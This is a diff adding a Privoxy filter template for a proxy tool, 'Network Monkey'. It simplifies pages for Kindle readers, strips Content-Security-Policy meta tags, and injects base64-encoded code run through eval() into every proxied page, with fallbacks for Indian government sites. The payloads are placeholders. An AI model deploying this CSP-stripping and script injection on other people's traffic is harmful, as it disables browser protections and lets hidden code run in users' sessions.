@@ -1,0 +1,31 @@
+# JIDU6811 Network Monkey - Privoxy Filter Template
+# Placeholders: __B64_PAYLOAD__ and __KINDLE_B64_PAYLOAD__ are replaced atomically by `netmonkey rebuild`
+
+CLIENT-HEADER-TAGGER: kindle-ua Tag Kindle and Silk User-Agents
+s@^User-Agent:.*(Kindle|Silk).*@KINDLE-DEVICE@i
+
+FILTER: netmonkey-strip-meta-csp Strip HTML meta Content-Security-Policy tags
+s@<meta[^>]*http-equiv=["']?Content-Security-Policy(-Report-Only)?["']?[^>]*>@@sig
+
+FILTER: kindle-diet Strip heavy scripts, media, and external CSS before sending to Kindle
+s|<script\b[^>]*>[\s\S]*?</script>||ig
+s|<iframe\b[^>]*>[\s\S]*?</iframe>||ig
+s|<video\b[^>]*>[\s\S]*?</video>||ig
+s|<audio\b[^>]*>[\s\S]*?</audio>||ig
+s|<canvas\b[^>]*>[\s\S]*?</canvas>||ig
+s|<svg\b[^>]*>[\s\S]*?</svg>||ig
+s|</?noscript[^>]*>||ig
+s|<link[^>]+rel=["']?stylesheet["']?[^>]*>||ig
+s|<style\b[^>]*>[\s\S]*?</style>||ig
+s|(<head[^>]*>)|$1<style>body{max-width:38em;margin:0 auto;padding:12px;font:18px/1.6 serif;color:black;background:white}img{max-width:100%;height:auto;filter:grayscale(100%) contrast(140%)}nav,aside,footer,[class*="ad"],[id*="ad"]{display:none!important}</style>|i
+s|(</body>)|<script>eval(atob("__KINDLE_B64_PAYLOAD__"))</script>$1|si
+s|(<body[^>]*>)|$1<script>eval(atob("__KINDLE_B64_PAYLOAD__"))</script>|siU
+s|(</head>)|<script>eval(atob("__KINDLE_B64_PAYLOAD__"))</script>$1|si
+
+FILTER: netmonkey-inject Inject Base64-encoded Network Monkey payload
+# Primary: inject before </body>
+s@(</body>)@<script>eval(atob("__B64_PAYLOAD__"))</script>$1@si
+# Fallback 1: malformed HTML without </body> -> inject right after <body...>
+s@(<body[^>]*>)@$1<script>eval(atob("__B64_PAYLOAD__"))</script>@siU
+# Fallback 2: malformed .gov.in/.nic.in without <body> -> inject before </head>
+s@(</head>)@<script>eval(atob("__B64_PAYLOAD__"))</script>$1@si
